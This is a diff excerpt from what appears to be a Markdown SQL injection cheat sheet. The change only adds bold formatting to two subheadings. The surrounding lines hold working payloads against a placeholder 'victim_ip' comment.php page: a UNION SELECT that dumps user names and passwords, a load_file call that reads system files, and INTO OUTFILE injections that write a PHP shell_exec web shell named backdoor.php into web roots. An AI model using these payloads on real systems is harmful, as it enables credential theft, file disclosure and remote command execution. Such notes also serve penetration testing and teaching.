@@ -37,10 +37,10 @@ http://victim_ip/comment.php?id=738 union select 1,2,3,4,concat(name,0x3a,passwo
 Notes:
 * Linux may have user permission restriction.
 
-To load file
+**To load file**
 * `http://victim_ip/comment.php?id=738 union select 1,2,3,4,load_file('c:/windows/system32/drivers/etc/hosts'),6 FROM users`
 
-To create file using outfile
+**To create file using outfile**
 * `http://victim-ip/comment.php?id=738 union all select 1,2,3,4,"<?php echo shell_exec($_GET['cmd']);?>",6 into OUTFILE 'c:/xampp/htdocs/backdoor.php'`
 * To put behind vulnerable param: `' union all select "<?php echo shell_exec($_GET['cmd']);?>" into OUTFILE '/var/www/backdoor.php' #`
 
